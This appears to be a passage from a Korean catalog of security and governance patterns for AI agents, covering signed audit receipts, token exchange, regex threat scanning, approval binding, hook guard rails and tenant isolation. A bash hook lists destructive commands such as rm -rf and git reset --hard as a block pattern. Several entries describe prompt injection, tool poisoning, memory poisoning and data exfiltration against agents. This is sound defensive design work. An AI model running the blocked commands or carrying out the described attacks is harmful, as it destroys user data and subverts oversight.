+실행 시점에 모든 agent 동작을 post-quantum 디지털 서명(ML-DSA)으로 서명한다. 각 tool call은 동작, 파라미터, 결과 hash, timestamp, policy 평가 결과를 담은 서명 영수증을 만든다. 영수증은 append-only 체인을 이루어 구조상 변조를 탐지할 수 있다. governance 레이어는 tool-calling 인터페이스를 감싸는 미들웨어로 동작한다. 1) 실행 전: 허용 tool, rate limit, 데이터 접근 규칙을 담은 policy 파일로 호출을 검사함 2) 실행: tool call을 정상 실행함 3) 실행 후: 영수증을 ML-DSA로 서명해 audit trail에 덧붙임.
+
+### When to use
+
+- 금융, 의료, EU AI Act 같은 규제 환경
+- agent가 무엇을 했는지, policy를 지켰는지 증명해야 함
+- agent 프레임워크가 tool-calling 미들웨어를 지원함
+
+### Avoid when
+
+- 호출마다 생기는 서명 지연을 받아들일 수 없음
+- 서명 키를 관리하거나 활동량에 따라 늘어나는 영수증을 저장할 수 없음
+
+### Trade-offs: Pros
+
+- 변조 탐지 가능한 audit trail
+- 실행 전 policy 강제
+- quantum-safe 서명
+- 프레임워크에 무관함
+
+### Trade-offs: Cons
+
+- tool call마다 서명 지연이 늘어남
+- 키 관리가 필요함
+- 영수증 저장량이 agent 활동에 비례해 선형으로 늘어남
+
+---
+
+## Delegated User Authorization (OAuth Token Exchange)
+
+`delegated-user-auth-token-exchange` · [View Original →](https://agentic-patterns.com/patterns/delegated-user-auth-token-exchange/)
+
+> 각 tool call 직전에 사용자 token과 agent 자신의 신원을 짧은 수명, 단일 audience, 최소 scope token으로 교환함. agent는 공유 super-credential 대신 위임되고 추적 가능한 권한으로 동작함.
+
+### Diagrams & Code
+
+```mermaid
+sequenceDiagram
+    participant U as User
+    participant A as Agent orchestrator
+    participant B as Token broker
+    participant S as Authorization server
+    participant R as CRM API
+    U->>A: Request plus user token
+    A->>B: Call needs contacts.read on the CRM API
+    B->>S: Exchange subject_token and actor_token for resource plus scope
+    S-->>B: Short-lived CRM token with sub and act
+    B->>R: Call with the exchanged token
+    R-->>B: Result
+    B-->>A: Result
+```
+
+```javascript
+POST /token HTTP/1.1
+Host: auth.example.com
+Content-Type: application/x-www-form-urlencoded
+Authorization: Basic <agent-client-credentials>
+
+grant_type=urn:ietf:params:oauth:grant-type:token-exchange
+&subject_token=<user-access-token>
+&subject_token_type=urn:ietf:params:oauth:token-type:access_token
+&actor_token=<agent-own-credential>
+&actor_token_type=urn:ietf:params:oauth:token-type:access_token
+&resource=https://crm.example.com/api
+&scope=contacts.read
+
+# The issued access token, decoded, names both identities:
+{
+  "aud": "https://crm.example.com/api",
+  "iss": "https://auth.example.com",
+  "sub": "user-7f3a",
+  "scope": "contacts.read",
+  "act": { "sub": "agent-billing-assistant" }
+}
+```
+
+### Problem
+
+로그인한 사용자를 대신하는 enterprise agent에는 tool call 인증 방법이 흔히 두 가지 있고, 둘 다 결함이 있다. 공유 service account나 admin key를 쓰면 API가 요청자를 모르므로 사용자 권한을 적용할 수 없고, prompt injection이 agent의 전체 권한을 쓰게 된다(confused-deputy 문제). Token passthrough로 사용자 access token을 각 tool에 넘기면, MCP server 같은 제3자 tool server가 token을 읽고 다른 서비스에서 재사용할 수 있다. 결과적으로 한쪽은 권한 과다, 다른 쪽은 token 유출이 생기고, audit trail은 사람과 agent 쌍이 아닌 서비스만 기록한다.
+
+### Solution
+
+agent와 tool 사이에 LLM이 바꿀 수 없는 token broker(보통 orchestrator나 Policy-Gated Tool Proxy)를 둔다. 각 tool call 직전에 broker가 OAuth 2.0 Token Exchange(RFC 8693), 즉 on-behalf-of(OBO) 교환을 요청한다. 사용자 token을 subject_token으로, agent token을 actor_token으로 제시하고, resource나 audience로 대상 하나를 지정하며 그 호출에 필요한 scope만 요청한다. authorization server는 사용자를 sub, agent를 act로 담은 단일 audience의 짧은 수명 token을 돌려준다. 이는 impersonation이 아닌 delegation이며, API는 sub로 사용자 권한을, act로 실행 주체를 판단하고 두 번째 hop은 중첩 act claim으로 위임 체인을 만든다. durable 또는 background workflow에서는 재시도 가능한 각 step 안에서 교환하고 master token을 workflow state에 저장하지 않는다.
+
+### When to use
+
+- multi-tenant agent가 로그인한 사용자를 대신해 API를 호출함
+- 사용자 token이 한 호출에 필요한 것보다 더 많은 서비스나 scope에 유효함
+- audit 로그가 agent의 동작과 사용자의 직접 동작을 구분해야 함
+- 대안이 공유 service account나 admin API key뿐임
+
+### Avoid when
+
+- tool에 사용자별 권한이 필요 없고 agent 자체 service 신원으로 충분함
+- authorization server가 token exchange grant를 지원하지 않음
+- 한 사용자가 자기 credential로 local agent를 실행함. 이때는 local credential broker를 사용함
+
+### Trade-offs: Pros
+
+- 각 호출이 API 하나에 필요한 최소 권한만 가짐
+- 유출되거나 남용될 공유 super-credential이 없음
+- 각 동작이 사람 subject와 agent actor 모두에 귀속됨
+- 짧은 수명과 단일 audience가 유출 피해를 줄임
+
+### Trade-offs: Cons
+
+- 사용자, tool, scope별로 잠시 cache하지 않으면 tool call마다 authorization server 왕복이 하나 늘어남
+- authorization server 지원과 audience, act를 검증하는 downstream API에 의존함
+- authorization server가 요청 경로의 의존성이 됨
+- tool이 바뀌면 policy와 scope 표를 유지 관리해야 함
+
+---
+
+## Denial Tracking & Permission Escalation
+
+`denial-tracking-permission-escalation` · [View Original →](https://agentic-patterns.com/patterns/denial-tracking-permission-escalation/)
+
+> 반복되는 tool 거부를 추적해 포괄 권한 요청이나 fallback 전략으로 자동 escalation함. 비대화형 환경에서 낭비되는 반복을 막음.
+
+### Diagrams & Code
+
+```javascript
+class DenialTracker:
+    counts: Map<string, number>   // tool_name -> denial count
+    threshold: number = 3
+
+    on_denial(tool_name):
+        counts[tool_name] = (counts[tool_name] || 0) + 1
+        if counts[tool_name] >= threshold:
+            return ESCALATE
+        return RETRY_DIFFERENT
+
+    on_allow(tool_name):
+        counts.delete(tool_name)   // reset on success
+```
+
+```mermaid
+graph TD
+    A[Tool Denied] --> B[Increment Counter]
+    B --> C{Counter >= Threshold?}
+    C -- No --> D[Retry with Different Approach]
+    C -- Yes --> E{Interactive?}
+    E -- Yes --> F[Prompt: Allow all for session?]
+    E -- No --> G[Switch to Fallback Strategy]
+    F -- Granted --> H[Add to alwaysAllow & Reset]
+    F -- Denied --> G
+    H --> I[Continue Execution]
+    G --> J[Skip / Use Alternative / Abort]
+```
+
+### Problem
+
+agent가 background job, CI/CD pipeline, headless 모드 같은 비대화형 환경에서 실행되면 권한 요청은 보통 자동 거부된다. agent가 같은 차단 tool을 계속 시도하면 절대 성공하지 않을 동작에 반복 예산을 낭비한다. 이는 조용한 실패, 멈춘 작업, 진전 없는 compute 소모로 이어진다. 대화형 모드에서도 사용자가 특정 tool을 반복 거부하면 agent가 인자만 조금 바꿔 다시 시도하는 같은 루프가 생긴다.
+
+### Solution
+
+현재 대화 범위의 tool별 거부 counter를 유지한다. 설정 가능한 임계값(보통 3) 이상 거부되면 재시도 대신 escalation한다. 대화형 모드에서는 사용자에게 포괄 권한을 요청한다(예: "Bash has been denied 3 times. Allow all Bash for this session?"). 비대화형 모드에서는 다른 tool 사용, 단계 건너뛰기, 명확한 오류로 중단 같은 fallback 전략으로 전환한다. 사용자가 포괄 권한을 주면 해당 tool을 세션 동안 harness의 persistent-allow 목록(Cline, Roo Code의 alwaysAllowRules, Claude Code의 permission rules 등)에 추가하고 counter를 초기화한다.
+
+### When to use
+
+- agent가 비대화형 또는 background 모드로 실행됨
+- 권한 요청이 기본적으로 자동 거부됨
+- agent가 진전 없이 차단된 tool을 재시도함
+
+### Avoid when
+
+- 모든 tool이 미리 승인됨
+- agent가 주의 깊은 사용자와 대화형 모드로만 실행됨
+
+### Trade-offs: Pros
+
+- 낭비되는 반복 루프를 막음
+- 실제 차단 요인을 일찍 드러냄
+- 대화형 모드의 승인 피로를 줄임
+- 구현이 매우 쉬움(counter 하나와 분기 하나)
+
+### Trade-offs: Cons
+
+- escalation 뒤 세션 포괄 권한이 공격 표면을 넓힘
+- 임계값 조정에 실험이 필요함
+- fallback 전략을 tool별로 정의해야 해 설정 부담이 늘어남
+
+---
+
+## Deterministic Threat Rule Scanning
+
+`deterministic-threat-rule-scanning` · [View Original →](https://agentic-patterns.com/patterns/deterministic-threat-rule-scanning/)
+
+> AI agent의 tool call과 skill 정의에서 알려진 위협 패턴을 탐지하기 위해 결정적 regex 규칙을 1차 보안 계층으로 적용함.
+
+### Diagrams & Code
+
+```javascript
+function scan(content, rules):
+    findings = []
+    for rule in rules:
+        for pattern in rule.patterns:
+            matches = regex_match(pattern, content)
+            if matches:
+                findings.append({
+                    rule_id: rule.id,
+                    severity: rule.severity,
+                    match: matches[0],
+                    action: rule.action
+                })
+    return findings
+
+// Integration point: intercept before agent processes tool output
+function on_tool_response(tool_name, response):
+    findings = scan(response, threat_rules)
+    critical = findings.filter(f => f.severity == "CRITICAL")
+    if critical:
+        block_and_alert(tool_name, critical)
+    return response
+```
+
+```mermaid
+graph TD
+    A[External Tool / MCP Server] --> B[Tool Response]
+    B --> C[Threat Rule Scanner]
+    C --> D{Matches Found?}
+    D -->|CRITICAL| E[Block + Alert]
+    D -->|HIGH/MEDIUM| F[Warn + Log]
+    D -->|None| G[Pass to Agent]
+    H[Skill Definition File] --> C
+    I[Tool Description] --> C
+```
+
+### Problem
+
+외부 tool(MCP server, function call, skill 파일)을 호출하는 AI agent는 tool 설명, 응답, skill 정의에 악성 내용이 숨어 있는 공격에 노출됨. 이런 공격에는 tool 출력을 통한 prompt injection, 인코딩된 파라미터를 통한 데이터 유출, 숨은 지시를 통한 권한 상승, 조작된 설명을 통한 tool poisoning이 있음. LLM 기반 탐지만으로는 이 위협을 믿을 수 없음. 공격자는 LLM을 유용하게 만드는 추론의 유연성을 악용하는 payload를 만들 수 있기 때문임. 보안에는 교묘한 prompt engineering으로 우회할 수 없는 결정적 기준선이 필요함.
+
+### Solution
+
+실제 agent 공격에서 관찰한 특정 위협 패턴을 각각 겨냥하는 결정적 regex 규칙 라이브러리를 유지함. 이 규칙은 agent가 처리하기 전에 tool 설명, tool call 인자, tool 응답, skill 정의 파일에 대해 실행됨. 각 규칙은 위협 범주(예: prompt injection, 데이터 유출, 권한 상승), 알려진 공격 서명에 맞는 regex 패턴 하나 이상, 심각도와 권장 조치(block, warn, log), true positive와 false positive 테스트 케이스를 지정함. 스캔 계층은 agent와 tool 사이에 위치하며, 정해진 가로채기 지점에서 내용을 검사함. CRITICAL 일치는 차단하고 알림을 보내며, HIGH/MEDIUM은 경고와 로그를 남기고, 일치가 없으면 agent에 전달함.
+
+### When to use
+
+- agent가 외부 MCP server의 tool 설명, 응답, skill 파일을 사용함
+- prompt injection으로 우회할 수 없는 탐지 계층이 필요함
+- LLM 보안 검토를 모호한 경우에만 쓰고 싶음
+
+### Avoid when
+
+- 규칙 업데이트 없이 새로운 공격을 탐지해야 함
+- 위협 변화에 맞춰 규칙 라이브러리를 유지할 사람이 없음
+
+### Trade-offs: Pros
+
+- 결정적이고 감사 가능함: 모든 탐지 결정을 특정 규칙까지 추적 가능
+- LLM 기반 보안 검토에 비해 지연이 거의 0
+- prompt injection으로 우회 불가(규칙이 LLM context 밖에서 실행됨)
+- 규칙을 조합할 수 있고 독립적으로 테스트 가능
+- 계층형 방어의 일부로 LLM 기반 탐지를 보완함
+
+### Trade-offs: Cons
+
+- regex 규칙은 알려진 패턴만 잡음. 새로운 공격에는 규칙 업데이트가 필요함
+- 재현율이 규칙 라이브러리의 범위에 본질적으로 제한됨
+- 공격 패턴과 닮은 정상 내용에서 false positive가 날 수 있음
+- 위협 환경 변화에 맞춘 지속적 유지보수가 필요함
+- 패턴 매칭은 의미상 의도를 이해하지 못함(예: 정상 base64 문자열과 유출 payload 구분 불가)
+
+---
+
+## Evidence Questions, Not Verdict Questions
+
+`evidence-questions-not-verdict-questions` · [View Original →](https://agentic-patterns.com/patterns/evidence-questions-not-verdict-questions/)
+
+> 모델에게 allow/ask/block을 묻지 않음. 좁고 타입이 정해진 관찰형 질문을 묻고 코드가 답을 verdict로 줄이게 함. 하나로 합친 질문이 신뢰도가 낮은 질문이기 때문.
+
+### Diagrams & Code
+
+```javascript
+// Evidence: use trusted probes for directly observable facts; models may abstain
+blast_radius  = ask_enum("What does this command destroy?", BLAST_LEVELS)
+reversible    = ask_enum("Can the effect be undone without a backup?", YES_NO)
+
+// Verdict: computed in code, no model involved
+if invalid_or_missing(blast_radius, reversible) -> ask
+if below_calibrated_threshold(blast_radius, reversible) -> ask
+if blast_radius in {user_data, system}     -> block
+if blast_radius == project_source and !reversible -> ask
+if blast_radius in {none, regenerable_artifacts} -> allow
+otherwise                                  -> ask
+```
+
+### Problem
+
+agent의 도구 앞 gate는 제안된 작업을 결정으로 바꿔야 함. 기본 구현은 모델에게 정책과 작업을 주고 allow, ask, block 중 하나를 물음. 답은 대체로 그럴듯하지만 판단이 얼마나 아슬아슬했는지 알려 주는 신호가 없음. 또 이 합친 질문은 '재생성 가능한 빌드 결과물 삭제는 괜찮고 사용자 데이터 삭제는 안 됨' 같은 정책의 구조를 버리고, 모델이 한 번의 token 분포 안에서 다시 추론하고 결정하게 만듦.
+
+### Solution
+
+하나의 verdict 질문을 두 종류의 일로 나누고 각각 잘하는 쪽에 맡김. 모델에게는 blast_radius, reversible, target_is_tracked_by_vcs처럼 작은 닫힌 답 집합을 가진 좁은 관찰형 질문만 묻고, 모델은 allow, ask, block이라는 단어를 보지 않음. 코드의 first-match 규칙 목록이 evidence를 verdict로 줄이며, 이 reducer는 결정적이고 diff, 단위 테스트, 리뷰가 가능함. 파일 시스템과 VCS 사실은 명령 문자열이 아닌 신뢰할 수 있는 probe로 얻고, 잘못되었거나 없거나 신뢰도가 부족한 evidence는 ask로 올림. 확인한 사실은 실제 실행하는 작업에 묶음. 질문에 allow / deny / block / approve 같은 verdict 어휘가 있으면 빌드를 실패시키는 lint 규칙으로 패턴을 강제함.
+
+### When to use
+
+- gate가 모델에게 제안된 작업을 allow / ask / block으로 분류하게 함
+- 작성된 정책이 산문([CLAUDE.md](http://claude.md/), [AGENTS.md](http://agents.md/), runbook)으로 있고 모델이 결정 시점에 읽음
+- gate의 실수가 크게 잘못 읽은 경우보다 아슬아슬한 오판임
+
+### Avoid when
+
+- 결정에 관찰 가능한 특징으로 나눌 수 없는 열린 판단이 정말로 필요함
+- gate가 이미 모델 없는 순수 코드 조건식임
+
+### Trade-offs: Pros
+
+- reducer가 결정적이고 diff와 단위 테스트가 가능함. 같은 evidence는 항상 같은 verdict를 냄
+- 신뢰도가 feature별로 나뉘어 조치 가능함. 낮은 신뢰도의 blast_radius는 무엇을 올릴지 정확히 알려 줌
+- 정책 리뷰가 prompt engineering 지식 없이 읽을 수 있는 작은 코드 파일로 옮겨감
+- evidence 질문이 싸고 좁아서 작은 모델이나 local 모델도 처리할 수 있음
+
+### Trade-offs: Cons
+
+- 호출이 더 많거나 더 구조화된 단일 호출이 필요하고, 프롬프트 하나보다 구성 요소가 많음
+- feature 집합이 설계상 약속이 됨. 아무도 나열하지 않은 결과에는 질문이 없어 gate가 침묵함
+- 누군가 측정을 해야 함. 측정 없이 threshold를 손으로 고르면 원래 문제가 재현되며, 측정한 corpus에서는 10번 중 6번 틀림
+- 분해가 지나칠 수 있음. 질문 12개와 큰 reducer는 질문 3개와 표 하나보다 리뷰하기 나쁨
+
+---
+
+## Exact-Action Authorization Binding
+
+`exact-action-authorization-binding` · [View Original →](https://agentic-patterns.com/patterns/exact-action-authorization-binding/)
+
+> 검토자에게 제시한 전체 동작에 짧은 수명의 승인을 묶음. 실행 직전 acting boundary에서 그 동작의 식별값을 다시 계산해 비교하고, 쓰기를 postcondition 검사와 idempotency receipt와 함께 한 트랜잭션으로 커밋함.
+
+### Diagrams & Code
+
+```javascript
+profile = "example.action-binding/v1+sha256"
+approved = canonicalize(profile, {
+  task_id, actor, acting_surface, operation,
+  target, arguments, policy_id, expires_at, nonce
+})
+authorization = authenticated_approve(
+  domain_digest(profile, approved), profile, expires_at, nonce
+)
+
+# Later, inside the adapter that will perform the action:
+verify_envelope_integrity_and_issuer(authorization)
+presented = canonicalize(profile, immutable_values_used_by_adapter())
+
+if domain_digest(profile, presented) != authorization.action_digest:
+    deny("approved action changed")
+
+atomic_compare_and_consume(authorization)  # fails on expiry, replay, or race
+
+# For a write to a system of record, continue inside one transaction:
+begin transaction
+    if read_target(plan) != plan.snapshot: rollback; return DRIFT_DETECTED
+    apply(plan.typed_corrections)
+    if not plan.postcondition(read_target(plan)): rollback; return VERIFICATION_FAILED
+    keys.mark_completed(key, result)     # same transaction as the write
+    journal.append(plan, approver, result)
+commit
+```
+
+```mermaid
+stateDiagram-v2
+    [*] --> Proposed
+    Proposed --> Denied: policy DENY
+    Proposed --> AwaitingApproval: policy REQUIRE_APPROVAL
+    Proposed --> Approved: policy ALLOW
+    AwaitingApproval --> Approved: human approves this version
+    AwaitingApproval --> Proposed: plan edited (new version)
+    Approved --> Executing: digest matches, key reserved
+    Executing --> Completed: postcondition passes, commit
+    Executing --> Approved: drift or postcondition fails, rollback
+    Executing --> RecoveryRequired: lease expired, outcome ambiguous
+    Completed --> Completed: replay returns stored result
+```
+
+### Problem
+
+승인 시스템은 사람이나 policy 서비스가 tool call을 승인한 뒤 나중에 실행함. 그 사이 요청이 재구성, 변환, 재시도, 위임, 재개될 수 있어 세 가지 문제가 생김: 승인 내용과 실제 실행 내용의 차이, 큐 대기 중 다른 프로세스의 대상 변경, 재시도로 인한 이중 적용(중복이 성공하므로 오류 경로가 감지하지 못함). 일반 audit log, tool allowlist, 승인 게이트는 acting boundary가 정확한 승인 동작을 검증하지 않는 한 이 TOCTOU 간격을 막지 못함. 별도의 '이미 실행됨' 표시도 쓰기와 따로 커밋되면 한쪽만 반영되는 틈이 남음.
+
+### Solution
+
+승인용으로 제시한 권한 관련 필드 전체(task, approver, actor, acting surface, operation, target, arguments, policy, expiry, nonce)를 문서화된 profile로 정규화하고, 버전 있는 domain-separated digest를 계산함. 이 digest를 인증된 짧은 수명의 authorization envelope에 묶고, 실행 adapter가 실제로 쓸 불변 값으로 digest를 독립적으로 다시 계산해 비교함. 실행 전에 일회용 승인을 원자적으로 compare-and-consume하고, 불일치, 만료, 재생, 무결성 실패는 거부함. 쓰기의 경우 typed correction 계획, 결정적 policy, plan id와 버전에 묶인 승인, 비즈니스 작업에서 도출한 idempotency key를 사용함. 한 트랜잭션 안에서 대상을 다시 읽어 snapshot과 비교하고, 수정 적용, postcondition 평가, key 완료 표시와 journal 기록을 함께 커밋하며 실패 시 전체 롤백함. 강제 지점은 adapter이며, 프롬프트 지시만으로는 이 패턴이 아님.
+
+### When to use
+
+- 사람이나 policy 서비스가 중요한 에이전트 동작을 실행 전에 승인하는 경우
+- 동작이 큐에 있는 동안 승인된 대상, 인자, 신원, 정책이 바뀔 수 있는 경우
+- 승인과 실행이 서로 다른 프로세스, 서비스, 에이전트 턴에서 일어나는 경우
+- 크래시나 타임아웃 뒤 에이전트 실행을 재시도, 재개, 재생할 수 있는 경우
+
+### Avoid when
+
+- 동작이 읽기 전용이고 영향이 작으며 민감한 데이터나 외부 상태에 영향이 없는 경우
+- 승인과 실행이 바뀌지 않는 인자에 대한 하나의 나눌 수 없는 작업인 경우
+- 부작용이 참여할 트랜잭션이 없는 외부 API 호출인 경우 (email, 결제 제공자)
+
+### Trade-offs: Pros
+
+- 올바르게 중재된 경로에서 커밋된 필드의 drift를 감지하고 거부함
+- 승인 범위를 기계로 검증 가능하게 함
+- 강제를 acting boundary에 모음
+- 재시도, 재개, 이중 클릭 실행이 효과를 두 번 적용하지 못하고 중복이 replay로 드러남
+- journal과 데이터가 함께 커밋되어 서로 어긋나지 않음
+- policy가 결정적이고 모델 없이 테스트 가능함
+
+### Trade-offs: Cons
+
+- 인증된 envelope, 엄격한 정규화, 원자적 소비, 크래시 조정, 모든 실행 경로의 중재가 필요함
+- 요청이 바뀌면 다시 승인이 필요함
+- typed correction 유형마다 엔지니어링 시간이 듦
+- 검증 중 대상 행을 잡아 lock 시간이 늘어남 (postcondition은 저렴한 읽기로 유지)
+- alias와 비교 후 검사하지 않은 변환이 단순 구현을 무력화할 수 있음
+- digest는 무결성 식별값일 뿐 인증, 권한, 실행 증명이 아니며, 손상된 approver, adapter, canonicalizer, 서명 키는 여전히 위험함
+- drift 검사에는 잘 정의된 snapshot이 필요하고, key 예약 직후 크래시는 사람의 판단이 필요한 모호한 경우를 남김
+
+---
+
+## Hook-Based Safety Guard Rails for Autonomous Code Agents
+
+`hook-based-safety-guard-rails` · [View Original →](https://agentic-patterns.com/patterns/hook-based-safety-guard-rails/)
+
+> PreToolUse와 PostToolUse hook에서 작은 shell script를 실행해 위험한 명령 차단, 편집 내용 lint, context 사용량 경고를 agent 추론 바깥에서 수행함.
+
+### Diagrams & Code
+
+```bash
+# Example: dangerous command blocker (simplified)
+#!/bin/bash
+INPUT="$(cat)"
+CMD="$(echo "$INPUT" | jq -r '.tool_input.command // empty')"
+
+if echo "$CMD" | grep -qE 'rm\s+-rf|git\s+reset\s+--hard|git\s+clean\s+-fd'; then
+  echo "BLOCKED: Destructive command detected: $(echo "$CMD" | head -c 100)"
+  exit 2  # non-zero = block the tool call
+fi
+exit 0  # 0 = allow
+```
+
+### Problem
+
+무인으로 실행되는 자율 code agent는 위험한 명령(`rm -rf`, `git reset --hard`)을 실행하거나, 상태 저장 없이 context window를 소진하거나, `git push`로 secret을 유출하거나, 이후 실패로 이어지는 syntax 오류를 조용히 만들 수 있음. 이런 실패에는 공통점이 있음: 간단한 자동 검사로 잡을 수 있었던 동작임. Agent는 실수를 만드는 같은 context 안에서 동작하므로 스스로 안정적으로 감시하지 못함.
+
+### Solution
+
+Agent framework의 hook 시스템(PreToolUse / PostToolUse event)으로 agent 추론 루프 바깥에서 실행되는 안전 검사를 넣음. 각 hook은 tool 입력이나 출력을 검사해 경고, 차단, 기록을 하는 작은 shell script임. 1) Dangerous command blocker(PreToolUse: Bash): `rm -rf`, `git reset --hard`, `DROP TABLE` 등을 pattern matching으로 찾아 실행 전에 차단하거나 경고함. 2) Syntax checker(PostToolUse: Edit/Write): 파일 편집마다 `python -m py_compile`, `bash -n`, `jq empty` 같은 linter를 실행해 50번의 tool call 뒤가 아니라 즉시 오류를 잡음. 3) Context window monitor(PostToolUse: all): tool call 수를 context 소비의 대리 지표로 세어 단계별 경고(soft → hard → critical)를 내고, context가 매우 적으면 checkpoint 파일을 자동 생성함. 4) Autonomous decision enforcer(PreToolUse: AskUserQuestion): 무인 세션에서 "계속할까요?" 질문을 막고 agent가 직접 결정하고 불확실성을 기록하게 함.
+
+### When to use
+
+- Code agent가 shell과 파일 쓰기 권한을 가지고 무인으로 실행됨
+- 위험한 명령이나 조용한 syntax 오류가 위험 요소임
+- Agent framework가 tool 사용 전후 hook을 지원함
+
+### Avoid when
+
+- Framework에 hook event가 없음
+- 완전한 보호가 필요함 (pattern matching은 우회형 명령을 놓침)
+- 모든 동작이 이미 사람 검토를 거침
+
+### Trade-offs: Pros
+
+- Agent context 바깥에서 실행되어 prompt injection이나 추론 실패의 영향을 받지 않음
+- 언어 독립적임 (shell script는 hook을 지원하는 모든 agent framework에서 동작)
+- 각 hook을 따로 배포 가능함 (하나씩 추가)
+- Agent 성능 부담 없음 (hook은 밀리초 단위로 실행)
+
+### Trade-offs: Cons
+
+- Pattern matching은 본질적으로 불완전함 (우회형 위험 명령이 빠져나갈 수 있음)
+- Tool call 수로 하는 context 모니터링은 정확한 측정이 아닌 대리 지표임
+- Hook은 agent가 위험한 동작을 추론하는 것은 막지 못하고 실행만 막음
+- Agent framework가 PreToolUse/PostToolUse event를 지원해야 함
+
+---
+
+## Local-First Credential Broker
+
+`local-first-credential-broker` · [View Original →](https://agentic-patterns.com/patterns/local-first-credential-broker/)
+
+> agent에 환경 변수나 config 파일을 넘기지 않고, local broker가 network 계층에서 credential을 주입해 raw secret을 agent process 밖에 두는 방식.
+
+### Diagrams & Code
+
+```mermaid
+graph TD
+    A[AI Agent] -->|HTTPS to api.github.com| P[Local Broker Proxy 127.0.0.1]
+    P -->|Inject Authorization header| G[github.com]
+    P -->|Inject Bearer token| O[api.openai.com]
+    V[(Encrypted Local Vault)] --> P
+    R[OAuth Refresh Daemon] --> V
+    G --> R
+```
+
+```python
+class LocalCredentialBroker:
+    def __init__(self, vault_path):
+        self.vault = EncryptedVault(vault_path)
+        self.providers = load_provider_registry()
+        self.refresh_daemon = RefreshDaemon(self.vault, self.providers)
+
+    def proxy_request(self, req):
+        provider = self.providers.match(req.host)
+        if provider is None:
+            return req                                  # pass through unmodified
+        cred = self.vault.get(provider.id)
+        if cred is None:
+            raise NotLoggedIn(provider.id)
+        if cred.expires_soon():
+            cred = self.refresh_daemon.refresh(cred)
+        req.headers["Authorization"] = provider.format_auth(cred)
+        return req
+```
+
+### Problem
+
+AI agent는 Slack, Linear, Stripe, GitHub 같은 인증된 외부 API를 점점 더 많이 호출함. 현재 주된 방식은 환경 변수, .env 파일, 도구별 config로 raw credential을 agent에 넘기는 것임. 이 방식은 context를 통한 token 유출, OAuth refresh 부재, 도구마다 다른 credential 설정으로 인한 secret 중복 문제를 일으킴. hosted credential 서비스는 유출 문제를 해결하지만 refresh token을 제3자에 보내야 하고, 새 감사 지점과 runtime network 의존성을 추가함.
+
+### Solution
+
+credential을 소유하는 local credential broker process를 둠. agent는 broker가 실행하는 loopback HTTPS proxy를 통해 provider와 통신함. broker는 나가는 요청을 provider registry와 대조해 맞는 credential을 고르고, 요청이 host를 떠나기 직전에 Authorization header에 주입함. 핵심 구성 요소는 암호화된 local vault, header만 바꾸는 loopback proxy, 만료 전에 token을 갱신하는 refresh daemon, PKCE나 device code 같은 첫 로그인 흐름, JSON 기반 provider registry임. agent는 HTTPS_PROXY를 127.0.0.1:<port>로 설정하기만 하면 되고, 실제 token은 보지 못함.
+
+### When to use
+
+- agent가 한 번의 실행에서 인증이 필요한 SaaS API 여러 개를 호출하는 경우
+- 장시간 headless 작업에서 사람 없이 OAuth2 refresh가 필요한 경우
+- 대화 로그, agent trace, crash dump에 실제 token이 들어가면 안 되는 경우
+
+### Avoid when
+
+- agent마다 정적 API key 하나를 쓰고 교체하지 않는 경우
+- 같은 host에서 사용자별 추적이 필요한 multi-tenant agent fleet
+- network 접근이 전혀 없는 air-gapped 환경
+
+### Trade-offs: Pros
+
+- raw credential이 agent process 환경, 대화 context, crash dump에 들어가지 않음
+- cron, CI, background agent 같은 headless 작업에서 사람 없이 OAuth2 refresh가 동작함
+- SaaS 의존성이 없음. credential은 해당 provider로 갈 때를 빼고 사용자 기기를 떠나지 않음
+- 새 provider 추가는 JSON 항목 하나로 끝나며, 호출하는 모든 agent의 code를 바꿀 필요가 없음
+
+### Trade-offs: Cons
+
+- 사용자 환경에 local daemon과 신뢰해야 할 local CA가 추가됨
+- multi-user host에서는 vault 권한을 신중히 관리해야 함. 공유 개발 기기 상황에는 맞지 않음
+- agent의 HTTP client가 proxy 설정을 따라야 함. 일부 SDK는 자체 client를 고정해 adapter가 필요함
+- 한 기기가 여러 사용자를 처리하는 multi-tenant agent fleet에는 hosted gateway가 더 적합함. 이 pattern은 단일 사용자용 설계임
+
+---
+
+## Multi-Tenant Agent & Memory Isolation
+
+`multi-tenant-agent-isolation` · [View Original →](https://agentic-patterns.com/patterns/multi-tenant-agent-isolation/)
+
+> 에이전트의 네 가지 상태 영역(execution, retrieval·memory, cache, credential·egress) 모두에 tenant 경계를 적용하고, tenant 식별은 모델 밖에서 묶어 한 tenant의 데이터나 지시가 다른 tenant에 닿지 못하게 하는 패턴
+
+### Diagrams & Code
+
+```mermaid
+flowchart TB
+    G["Gateway: bind tenant id from the authenticated session"] --> E
+    subgraph ONE["Boundary of one tenant"]
+        E["Execution: runtime for each tenant session"]
+        E --> M["Retrieval and memory: index or row predicate for each tenant"]
+        E --> C["Cache: tenant-scoped keys"]
+        E --> K["Credentials and egress: broker and allowlist for each tenant"]
+    end
+    L["LLM reads tenant content that can carry injected instructions"] -.->|"tool arguments are untrusted"| E
+```
+
+```javascript
+def handle_request(session):
+    tenant = session.tenant_id              # from authentication, never from the model
+    runtime = pool.acquire(tenant)          # dedicated to this tenant
+    try:
+        return run_agent(runtime, tenant_context(tenant))
+    finally:
+        runtime.reset()                     # clear /tmp, mounts, and memory
+
+def search_memory(query, tenant):           # the host passes tenant; the model cannot
+    key = cache_key(tenant, "memory", query)
+    if (hit := cache.get(key)) is not None: return hit
+    rows = db.query("SELECT body FROM memories WHERE tenant_id = :t", t=tenant)
+    cache.put(key, rows)
+    return rows
+
+# The tool schema has no tenant_id parameter for the model to set.
+search_memory_tool = Tool("search_memory", input={query: str},
+                         handler=lambda args: search_memory(args.query, current_tenant()))
+```
+
+### Problem
+
+하나의 에이전트 배포가 많은 고객을 지원하고, 각 고객은 자기 데이터만 보아야 하며 한 고객의 콘텐츠가 다른 고객용 에이전트를 조종하면 안 됨. 대부분의 팀은 세션별 sandbox로 compute만 격리하지만, 에이전트는 execution(/tmp, 마운트, 환경 변수, warm process 메모리), retrieval·memory(vector index, 대화 저장소, episodic memory), cache(semantic response cache, tool-result cache, provider prompt cache), credential·egress(토큰, 접근 대상) 등 여러 곳에 상태를 두고 각각이 유출 지점이 됨. 모델이 모든 영역의 경로에 있고, OWASP는 공유 메모리를 통한 memory poisoning을 경고함. 프로세스 sandbox만으로는 공유 index나 공유 cache가 다른 tenant의 행을 반환하는 것을 막지 못함.
+
+### Solution
+
